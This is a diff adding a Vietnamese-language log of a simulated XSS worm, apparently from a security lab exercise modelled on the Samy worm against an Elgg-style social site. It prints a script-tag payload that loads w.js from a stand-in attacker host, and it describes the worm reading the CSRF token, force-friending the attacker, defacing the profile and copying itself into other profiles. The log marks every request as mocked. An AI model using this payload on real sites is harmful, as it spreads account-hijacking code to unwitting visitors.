@@ -1,0 +1,25 @@
+
+================ BẮT ĐẦU DEMO MÔ PHỎNG w.js (SIMULATION ONLY) ================
+Payload link-based minh họa: <script src=http://ATTACKER_IP:8000/w.js></script>  (độ dài 50 ký tự mẫu)
+
+================ MÔ PHỎNG WORM TRÊN NẠN NHÂN: alice ================
+Bước 1: (worm thật) được tải qua <script src=...> khi nạn nhân xem profile.
+   [mock] Worm thật sẽ đọc CSRF token từ trang (vd elgg.security.token).
+Bước 2: (a) Tự động kết bạn với attacker.
+   [mock] POST (giả) kết bạn: 'alice' -> 'samy'
+Bước 3: (b) Đổi About me.
+   [mock] POST (giả) sửa profile của 'alice'
+Bước 4: (c) Ghi lại payload vào Brief Description (self-propagation).
+   [mock] POST (giả) sửa profile của 'alice'
+Kết quả mô phỏng hồ sơ 'alice':
+   - friends : ["samy"]
+   - about   : Tài khoản này đã bị Hack bởi 23001918
+   - brief   : <script src=http://ATTACKER_IP:8000/w.js></script>
+   - infected: true  (chỉ cờ giả lập trong bộ nhớ)
+
+================ GIẢI THÍCH LAN TRUYỀN (chỉ log, không thực thi) ================
+Hồ sơ 'alice' hiện mang payload trong Brief Description.
+=> Trên app THẬT, bất kỳ ai xem 'alice' sẽ tải lại w.js và lặp lại chu trình.
+=> Trong mô phỏng này, ta KHÔNG tự động làm điều đó để tránh phát tán.
+
+================ KẾT THÚC DEMO — không có request thật nào được gửi ================
